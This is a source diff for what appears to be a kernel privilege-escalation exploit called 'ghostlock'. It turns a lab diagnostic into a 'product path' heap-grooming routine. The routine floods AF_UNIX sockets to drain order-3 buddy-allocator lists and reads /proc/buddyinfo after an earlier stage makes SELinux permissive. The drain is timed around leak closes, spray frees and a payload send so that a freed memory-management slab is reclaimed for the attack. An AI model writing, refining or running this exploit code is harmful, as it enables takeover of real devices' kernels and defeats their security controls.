@@ -1,6 +1,7 @@
 #include "common.h"
 #include "kernel/runtime_struct_offsets.h"
 
+#include <algorithm>
 #include <array>
 #include <string_view>
 #include "route/route_policy.hpp"
@@ -1298,10 +1299,10 @@ namespace ghostlock::support {
          * the leaked slab address.  GHOSTLOCK_LAB_DRAIN_SENDS selects K; the
          * sockets are deliberately left open so the frag pages stay allocated
          * through the route. */
-        /* Lab diagnostic: total free blocks at order 3 from /proc/buddyinfo
-         * (world-readable; sums every zone line). Used to see whether the
-         * drain actually emptied the order-3 lists on this boot. */
-        auto lab_order3_free = []() -> long long {
+        /* Total free blocks at order 3 across zones, from /proc/buddyinfo.
+         * The file is 0444; SELinux gates it while enforcing and W1 makes
+         * SELinux permissive, so the stage can read it. -1 when unreadable. */
+        auto order3_total_free = []() -> long long {
             int fd = open("/proc/buddyinfo", O_RDONLY | O_CLOEXEC);
             if (fd < 0) return -1;
             char b[2048];
@@ -1334,19 +1335,13 @@ namespace ghostlock::support {
             }
             return total;
         };
-        auto lab_drain_order3 = [&]() {
-            const char *drain_env = getenv("GHOSTLOCK_LAB_DRAIN_SENDS");
-            if (drain_env == nullptr) return;
-            int32_t want = atoi(drain_env);
-            if (want <= 0) return;
-            if (want > 4096) want = 4096;
-            const char *report_env = getenv("GHOSTLOCK_LAB_DRAIN_REPORT");
-            const bool report = report_env != nullptr && report_env[0] == '1';
-            const long long before = report ? lab_order3_free() : 0;
+        /* One batch of drain messages, spread over as many sockets as the
+         * per-socket wmem budget needs (~200). The sockets stay open: the frags
+         * must stay allocated until after the payload send. */
+        auto drain_send_batch = [&](int32_t n) -> int32_t {
             constexpr int32_t kMsgsPerSocket = 200;
             int32_t sent = 0;
-            int32_t sockets = 0;
-            for (int32_t s = 0; s < (want + kMsgsPerSocket - 1) / kMsgsPerSocket; s++) {
+            while (sent < n) {
                 std::array<int32_t, 2> drain_sv{-1, -1};
                 if (socketpair(AF_UNIX, SOCK_STREAM, 0, drain_sv.data()) != 0) break;
                 int32_t drain_sndbuf = 8 << 20;
@@ -1356,19 +1351,75 @@ namespace ghostlock::support {
                 if (drain_flags >= 0) {
                     fcntl(drain_sv[0], F_SETFL, drain_flags | O_NONBLOCK);
                 }
-                sockets++;
-                for (int32_t i = 0; i < kMsgsPerSocket && sent < want; i++) {
+                const int32_t cap = std::min(kMsgsPerSocket, n - sent);
+                int32_t got = 0;
+                for (int32_t i = 0; i < cap; i++) {
                     errno = 0;
-                    const ssize_t r = sendmsg(drain_sv[0], &msg, MSG_DONTWAIT);
-                    if (r <= 0) break;
-                    sent++;
+                    if (sendmsg(drain_sv[0], &msg, MSG_DONTWAIT) <= 0) break;
+                    got++;
                 }
+                sent += got;
+                if (got == 0) break;
                 /* fds stay open on purpose (see above) */
             }
-            pr_info("[lab] order-3 drain sent=%d want=%d sockets=%d"
-                    " free3=%lld->%lld\n",
-                    sent, want, sockets, before,
-                    report ? lab_order3_free() : 0LL);
+            return sent;
+        };
+        /* Delivery drain (plan §5.2.2). The freed mm slab coalesces with its
+         * physical order-3 buddy unless that buddy is allocated, and the
+         * order-3 free lists are deep enough that the payload send never walks
+         * to a merged block. Draining order-3 blocks right before the leak
+         * close pins the buddy and leaves the close's block among the first
+         * frags. The requirement is the *unmovable* order-3 depth, which is
+         * per-boot state -- no static count is safe. unmovable <= total, and
+         * the total is readable from /proc/buddyinfo after W1, so the product
+         * path drains until the total is <= the margin (or stops falling), under
+         * a hard cap. GHOSTLOCK_LAB_DRAIN_SENDS forces an exact count for
+         * measurements; an unreadable counter falls back to a fixed overshoot
+         * (probabilistic, §5.2.2). */
+        auto drain_order3_lists = [&]() {
+            if (const char *fixed_env = getenv("GHOSTLOCK_LAB_DRAIN_SENDS")) {
+                int32_t fixed = atoi(fixed_env);
+                if (fixed > 0) {
+                    if (fixed > 8192) fixed = 8192;
+                    const int32_t sent = drain_send_batch(fixed);
+                    pr_info("[drain] fixed sent=%d want=%d free3=%lld\n", sent,
+                            fixed, order3_total_free());
+                    return;
+                }
+            }
+            int32_t margin = 8;
+            if (const char *v = getenv("GHOSTLOCK_LAB_DRAIN_MARGIN")) {
+                const int n = atoi(v);
+                if (n >= 0 && n <= 64) margin = n;
+            }
+            int32_t cap = 4096;
+            if (const char *v = getenv("GHOSTLOCK_LAB_DRAIN_CAP")) {
+                const int n = atoi(v);
+                if (n >= 128 && n <= 8192) cap = n;
+            }
+            constexpr int32_t kBatch = 256;
+            const long long t0 = order3_total_free();
+            if (t0 < 0) {
+                const int32_t sent = drain_send_batch(1024);
+                pr_info("[drain] no-counter sent=%d (buddyinfo unreadable; "
+                        "probabilistic overshoot)\n", sent);
+                return;
+            }
+            int32_t sent = 0;
+            long long t = t0;
+            while (sent < cap && t > margin) {
+                const int32_t b = std::min(kBatch, cap - sent);
+                const int32_t got = drain_send_batch(b);
+                if (got <= 0) break;
+                sent += got;
+                const long long next = order3_total_free();
+                if (next < 0) break;
+                const bool progress = next <= t - got / 4;
+                t = next;
+                if (!progress) break;
+            }
+            pr_info("[drain] sent=%d free3=%lld->%lld margin=%d cap=%d\n", sent,
+                    t0, t, margin, cap);
         };
 
         const char *no_shaping_env = getenv("GHOSTLOCK_LAB_NO_SHAPING");
@@ -1483,14 +1534,14 @@ namespace ghostlock::support {
              * leak close empties it. */
             close_pre_memfds();
             close_post_memfds();
-            lab_drain_order3();
+            drain_order3_lists();
             close_leak_memfd();
             free_spray_range(trigger_objs, spray_ctx.childs.size());
         } else {
             close_pre_memfds();
             close_post_memfds();
             if (lab_leak_first) {
-                lab_drain_order3();
+                drain_order3_lists();
                 close_leak_memfd();
             }
             free_spray_range(0, spray_ctx.childs.size());
@@ -1546,7 +1597,7 @@ namespace ghostlock::support {
              * before the shaping close and the yields give foreign tasks a
              * window. */
             if (lab_leak_early && !lab_leak_first) {
-                lab_drain_order3();
+                drain_order3_lists();
                 close_leak_memfd();
             }
             close_shaping_sockets();
@@ -1556,7 +1607,7 @@ namespace ghostlock::support {
         sched_yield();
         sched_yield();
         if (!lab_leak_late && !lab_leak_first && !lab_leak_early) {
-            lab_drain_order3();
+            drain_order3_lists();
             close_leak_memfd();
         }
         int32_t reclaim_sends = static_cast<int32_t>(kernel::SKB_RECLAIM_SENDS);
